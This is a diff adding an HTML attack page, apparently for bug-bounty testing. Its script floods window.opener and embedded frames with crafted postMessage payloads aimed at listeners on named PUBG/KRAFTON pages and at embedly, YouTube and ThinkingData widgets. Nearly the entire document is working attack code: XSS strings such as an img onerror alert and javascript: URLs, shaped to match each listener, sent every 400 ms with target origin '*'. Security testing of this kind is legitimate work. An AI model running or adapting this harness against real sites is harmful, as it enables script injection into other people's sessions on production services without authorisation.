@@ -1,0 +1,50 @@
+<!doctype html>
+<html><head>
+<meta name="robots" content="noindex, nofollow"><meta charset="utf-8"><title>postMessage battery (hunt 35 / intent 11519)</title></head>
+<body>
+<h1>Attacker-origin postMessage battery</h1>
+<p>This page demonstrates whether third-party message listeners mounted on in-scope PUBG/KRAFTON pages
+act on messages from a foreign origin. It posts crafted messages to <code>window.opener</code>
+(and to any iframe it holds) every 400 ms. Payloads are inert markers plus alert(document.domain).</p>
+<pre id="log"></pre>
+<script>
+var L=document.getElementById('log');
+function log(s){L.textContent+=s+"\n";}
+var X = "<img src=x onerror=alert(document.domain)>";
+var payloads = [
+ // embedly platform.js (cdn.embedly.com/widgets/platform.js) - top listener JSON.parses e.data
+ JSON.stringify({method:"resize",height:"400",width:"400",sid:"zq",src:"https://cdn.embedly.com/widgets/media.html"}),
+ JSON.stringify({method:"resize",height:X,width:X,src:"https://cdn.embedly.com/widgets/media.html"}),
+ JSON.stringify({method:"card.load",html:X,src:"https://cdn.embedly.com/widgets/card.html",listener:"zq"}),
+ JSON.stringify({event:"card.load",listener:"zq",html:X,src:"https://cdn.embedly.com/widgets/card.html"}),
+ JSON.stringify({method:"modal.open",url:"javascript:alert(document.domain)",src:"https://cdn.embedly.com/widgets/modal.html"}),
+ // YouTube iframe api (www-widgetapi.js)
+ JSON.stringify({event:"infoDelivery",id:0,channel:"widget",info:{videoData:{title:X},videoUrl:"javascript:alert(document.domain)"}}),
+ JSON.stringify({event:"initialDelivery",id:0,channel:"widget",info:{videoData:{title:X}}}),
+ JSON.stringify({event:"apiInfoDelivery",id:0,channel:"widget",info:{title:X}}),
+ // player bridges on creators.krafton.com
+ JSON.stringify({eventType:"play"}),
+ {cmd:"PonReady"}, {cmd:"PupdateMediaEvent",event:{type:"play",currentTime:1}},
+ {"x-tiktok-player":true,type:"onPlayerReady"},
+ // ThinkingData
+ "__ta_init_port__",
+ // generic shapes
+ {type:"html",html:X}, {type:"navigate",url:"javascript:alert(document.domain)"},
+ {action:"write",content:X}, {message:X}, {msg:X}, X,
+ JSON.stringify({type:"height",height:X}), JSON.stringify({type:"clipboardText",text:X}),
+ "requestToken", "loginButtonClicked", "200"
+];
+var i=0, sent=0;
+function tick(){
+  var p = payloads[i % payloads.length]; i++;
+  var targets=[];
+  if (window.opener) targets.push(window.opener);
+  for (var k=0;k<window.frames.length;k++) targets.push(window.frames[k]);
+  targets.forEach(function(t){ try{ t.postMessage(p,"*"); sent++; }catch(e){} });
+  if (i % payloads.length === 0) log("round done, sent="+sent);
+  if (i < payloads.length*4) setTimeout(tick,400); else log("FINISHED sent="+sent);
+}
+setTimeout(tick,800);
+log("opener present: "+(!!window.opener));
+</script>
+</body></html>
